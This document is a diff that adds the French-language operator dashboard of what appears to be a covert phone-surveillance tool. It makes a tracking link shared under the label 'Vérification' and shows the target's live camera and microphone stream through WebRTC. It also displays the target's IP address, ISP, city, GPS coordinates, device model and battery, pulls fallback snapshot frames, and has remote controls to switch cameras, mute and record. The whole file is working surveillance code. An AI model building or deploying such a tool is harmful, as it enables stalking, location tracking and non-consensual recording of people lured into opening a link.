@@ -1,0 +1,216 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<title>Direct</title>
+<style>
+  :root{color-scheme:dark}
+  body{font:14px/1.5 ui-monospace,Menlo,monospace;background:#0e1116;color:#d7dde5;margin:0;padding:14px}
+  h1{font-size:14px;color:#9ec5ff;margin:0 0 8px}
+  .card{background:#131a22;border:1px solid #243040;border-radius:12px;padding:12px;margin:10px 0}
+  .row{display:flex;flex-wrap:wrap;gap:8px;margin:8px 0;align-items:center}
+  button{background:#1b2430;border:1px solid #2f3d4f;color:#cfe1ff;padding:9px 12px;border-radius:9px;cursor:pointer;font:inherit}
+  button:hover{background:#22303f}
+  button.p{background:#1d4ed8;border-color:#2563eb;color:#fff}
+  button.on{background:#0f5132;border-color:#198754;color:#d1f5e0}
+  video{width:100%;max-width:640px;border-radius:12px;background:#000;display:block}
+  #link{flex:1;min-width:200px;background:#080b0f;border:1px solid #1e2733;color:#9ec5ff;padding:9px;border-radius:8px;font:inherit}
+  .ok{color:#4ade80}.ko{color:#f87171}.wait{color:#fbbf24}
+  .k{color:#8fa3b8}.v{color:#e6edf5}
+  #code{font-size:26px;letter-spacing:4px;color:#fff}
+  img#snap{max-width:220px;border-radius:8px;border:1px solid #243040;display:block}
+  a{color:#7cc4ff}
+</style>
+</head>
+<body>
+<h1>🛰️ Tableau de bord — direct</h1>
+
+<div class="card">
+  <div class="row">
+    <span class="k">code</span> <span id="code">----</span>
+    <span class="k">statut</span> <span id="stat" class="wait">—</span>
+  </div>
+  <div class="row">
+    <input id="link" readonly />
+    <button id="copy">📋 Copier</button>
+    <button id="share">📤 Partager</button>
+    <button id="reload" class="p">▶ Écouter maintenant</button>
+  </div>
+  <div class="row"><img id="qr" alt="" width="120" height="120" /></div>
+</div>
+
+<div class="card">
+  <video id="remote" autoplay playsinline></video>
+  <div class="row">
+    <button id="snd">🔊 Activer le son</button>
+    <button id="flip">📷 Changer de caméra</button>
+    <button id="mute">🔇 Muet</button>
+    <button id="rec">⏺ Enregistrer</button>
+    <button id="stop">⏹ Arrêter la capture</button>
+  </div>
+</div>
+
+<div class="card">
+  <div id="info" class="k">infos appareil : en attente…</div>
+  <div class="row"><img id="snap" alt="aperçu" /></div>
+</div>
+
+<script>
+/* ================= config ================= */
+const ICE = { iceServers: [
+  { urls: ['stun:stun.l.google.com:19302', 'stun:stun1.l.google.com:19302'] },
+  { urls: 'turn:openrelay.metered.ca:80',  username: 'openrelayproject', credential: 'openrelayproject' },
+  { urls: 'turn:openrelay.metered.ca:443', username: 'openrelayproject', credential: 'openrelayproject' }
+]};
+/* ========================================= */
+
+const SIG = new URL('/.netlify/functions/signal', location.href).href;
+const COL = new URL('/.netlify/functions/collect', location.href).href;
+const $ = s => document.querySelector(s);
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+let ID = (new URLSearchParams(location.search).get('id') || '').toUpperCase().replace(/[^A-Z0-9]/g, '');
+if (ID.length < 4) ID = Math.random().toString(36).slice(2, 8).toUpperCase();
+history.replaceState(null, '', '?id=' + ID);
+
+const LINK = new URL('r.html?id=' + ID, location.href).href;
+$('#code').textContent = ID;
+$('#link').value = LINK;
+$('#qr').src = 'https://api.qrserver.com/v1/create-qr-code/?size=240x240&data=' + encodeURIComponent(LINK);
+$('#qr').onerror = () => $('#qr').style.display = 'none';
+
+const setStat = (m, cls = 'wait') => { const e = $('#stat'); e.textContent = m; e.className = cls; };
+
+/* ---------- connexion WebRTC ---------- */
+let pc = null, lastSdp = '', running = true;
+
+function waitIce(conn, ms = 3500){
+  return new Promise(res => {
+    if (conn.iceGatheringState === 'complete') return res();
+    const t = setTimeout(done, ms);
+    function done(){ clearTimeout(t); conn.removeEventListener('icegatheringstatechange', h); res(); }
+    function h(){ if (conn.iceGatheringState === 'complete') done(); }
+    conn.addEventListener('icegatheringstatechange', h);
+  });
+}
+
+async function answerOffer(offer){
+  setStat('appel en cours…');
+  try{ pc && pc.close(); }catch(e){}
+  pc = new RTCPeerConnection(ICE);
+
+  pc.ontrack = ev => {
+    const v = $('#remote');
+    v.srcObject = ev.streams[0] || new MediaStream([ev.track]);
+    v.muted = false;
+    v.play().catch(() => setStat('connecté — tape 🔊 Activer le son', 'ok'));
+    setStat('● EN DIRECT', 'ok');
+  };
+  pc.onconnectionstatechange = () => {
+    const s = pc.connectionState;
+    if (s === 'connected') setStat('● EN DIRECT', 'ok');
+    if (s === 'disconnected') setStat('signal instable…', 'wait');
+    if (s === 'failed') setStat('échec média (NAT) — aperçu de secours', 'ko');
+    if (s === 'closed') setStat('terminé', 'wait');
+  };
+
+  await pc.setRemoteDescription(new RTCSessionDescription(offer));
+  const a = await pc.createAnswer();
+  await pc.setLocalDescription(a);
+  await waitIce(pc);
+  await fetch(SIG + '?id=' + ID, {
+    method: 'POST', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ answer: { type: pc.localDescription.type, sdp: pc.localDescription.sdp } })
+  });
+}
+
+async function pollOffer(){
+  while (running){
+    try{
+      const j = await (await fetch(SIG + '?id=' + ID + '&get=offer', { cache: 'no-store' })).json();
+      if (j.offer){
+        const sig = j.offer.sdp.slice(0, 200) + j.offer.sdp.length;
+        if (sig !== lastSdp){ lastSdp = sig; await answerOffer(j.offer); }
+      } else if (!pc){
+        setStat('en attente que le téléphone ouvre le lien…');
+      }
+    }catch(e){ setStat('serveur injoignable', 'ko'); }
+    await sleep(1200);
+  }
+}
+
+/* ---------- infos + aperçu de secours ---------- */
+function esc(s){ return String(s ?? '').replace(/[<>&"]/g, c => ({'<':'&lt;','>':'&gt;','&':'&amp;','"':'&quot;'}[c])); }
+async function refreshMeta(){
+  try{
+    const m = await (await fetch(COL + '?id=' + ID + '&read=meta', { cache: 'no-store' })).json();
+    if (m && (m.ipinfo || m.geo || m.device)){
+      const g = m.geo || {}, ip = m.ipinfo || {}, d = m.device || {};
+      $('#info').innerHTML =
+        `<div><span class="k">IP</span> <span class="v">${esc(ip.ip || '')}</span>` +
+        `${ip.city ? ' · ' + esc(ip.city) + ', ' + esc(ip.country || '') : ''}` +
+        `${ip.isp ? ' · ' + esc(ip.isp) : ''}</div>` +
+        (g.lat ? `<div><span class="k">GPS</span> <span class="v">${esc(g.lat)}, ${esc(g.lon)}</span>` +
+                 ` ±${esc(g.acc)} m <a href="https://www.google.com/maps?q=${esc(g.lat)},${esc(g.lon)}" target="_blank">carte</a></div>` : '') +
+        `<div><span class="k">appareil</span> <span class="v">${esc(d.model || d.platform || '')}</span>` +
+        ` · écran ${esc(d.screen || '')} · ${esc(d.tz || '')}` +
+        `${d.battery != null ? ' · batterie ' + esc(d.battery) + '%' : ''}</div>` +
+        `<div><span class="k">cam/mic</span> ${esc(d.cams ?? '?')} caméra(s), ${esc(d.mics ?? '?')} micro(s)` +
+        ` · <span class="k">maj</span> ${esc(m._server && m._server.t || '')}</div>`;
+    }
+  }catch(e){}
+}
+setInterval(refreshMeta, 5000); refreshMeta();
+
+setInterval(() => {
+  if (pc && pc.connectionState === 'connected') { $('#snap').style.display = 'none'; return; }
+  $('#snap').style.display = 'block';
+  $('#snap').src = COL + '?id=' + ID + '&read=frame&t=' + Date.now();
+}, 2500);
+
+/* ---------- contrôles à distance ---------- */
+const ctrl = obj => fetch(SIG + '?id=' + ID, {
+  method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ ctrl: obj })
+}).catch(()=>{});
+
+$('#snd').onclick  = () => { const v = $('#remote'); v.muted = false; v.play().catch(()=>{}); };
+$('#flip').onclick = () => ctrl({ switch: Date.now() });
+let muted = false;
+$('#mute').onclick = () => { muted = !muted; ctrl({ mute: muted }); $('#mute').textContent = muted ? '🔊 Son' : '🔇 Muet'; };
+$('#stop').onclick = () => ctrl({ stop: Date.now() });
+
+let rec = null, chunks = [];
+$('#rec').onclick = () => {
+  const s = $('#remote').srcObject;
+  if (!s) return alert('Aucun flux à enregistrer (le direct doit être actif).');
+  if (!rec){
+    const mime = MediaRecorder.isTypeSupported('video/webm;codecs=vp9,opus') ? 'video/webm;codecs=vp9,opus' : 'video/webm';
+    rec = new MediaRecorder(s, { mimeType: mime });
+    rec.ondataavailable = e => e.data.size && chunks.push(e.data);
+    rec.onstop = () => {
+      const a = document.createElement('a');
+      a.href = URL.createObjectURL(new Blob(chunks, { type: 'video/webm' }));
+      a.download = 'session-' + ID + '-' + Date.now() + '.webm';
+      a.click(); chunks = []; rec = null; $('#rec').textContent = '⏺ Enregistrer'; $('#rec').className = '';
+    };
+    rec.start(1000); $('#rec').textContent = '⏹ Stop enreg.'; $('#rec').className = 'on';
+  } else rec.stop();
+};
+
+$('#copy').onclick = async () => {
+  try{ await navigator.clipboard.writeText(LINK); $('#copy').textContent = '✅ Copié'; }
+  catch(e){ $('#link').select(); document.execCommand('copy'); }
+  setTimeout(() => $('#copy').textContent = '📋 Copier', 1500);
+};
+$('#share').onclick = () => navigator.share
+  ? navigator.share({ title: 'Vérification', url: LINK }).catch(()=>{})
+  : $('#copy').click();
+$('#reload').onclick = () => { fetch(SIG + '?id=' + ID, { method:'POST',
+  headers:{'Content-Type':'application/json'}, body: JSON.stringify({ offer: null, answer: null }) }).catch(()=>{});
+  lastSdp = ''; setStat('relance…'); };
+
+pollOffer();
+</script>
+</body>
+</html>
